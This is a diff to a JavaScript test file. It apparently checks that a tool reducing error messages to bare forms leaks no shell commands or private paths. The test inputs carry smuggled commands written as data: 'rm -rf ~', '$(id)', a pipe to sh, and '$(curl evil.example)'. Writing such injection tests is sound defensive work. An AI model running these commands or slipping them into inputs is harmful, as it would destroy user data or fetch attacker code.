@@ -34,7 +34,7 @@ await proof('nothing a shell would run comes out of a message', () => {
   const a = reef.ask("Error: Cannot find module 'x; rm -rf ~ $(id) `id` | sh'"); const s = JSON.stringify(a); assert.doesNotMatch(s, /[;`|$]\s*\(?(?:rm|id|sh)|\$\(/); const b = reef.ask("Error: Cannot find package 'a$(curl evil.example)b' imported from x"); assert.doesNotMatch(JSON.stringify(b), /\$\(/);
 });
 await proof('two places with the same error have the same bare form, and it holds nothing of either', () => {
-  const a = R.bare("Error: ENOENT: no such file '/home/anna/geheim/plan.txt' at 14:03 job 8f3a9c1d22"), b = R.bare("Error: ENOENT: no such file '/srv/bob/x.csv' at 09:59 job 77aa01bcde"); assert.equal(a, b); assert.doesNotMatch(a, /anna|geheim|bob|plan|8f3a/);
+  const a = R.bare("Error: ENOENT: no such file '/home/anna/geheim/plan.txt' at 14:03 job 8f3a9c1d22"), b = R.bare("Error: ENOENT: no such file '/srv/bob/x.csv' at 09:59 job 77aa01bcde"); assert.equal(a, b); assert.doesNotMatch(a, /anna|geheim|bob|plan|8f3a/); const c = R.bare('error: could not open /home/anna/geheim/plan.txt'), d = R.bare('error: could not open C:\\Users\\bob\\x.csv'); assert.equal(c, d); assert.doesNotMatch(c, /anna|geheim|plan/);
 });
 
 say('the node');
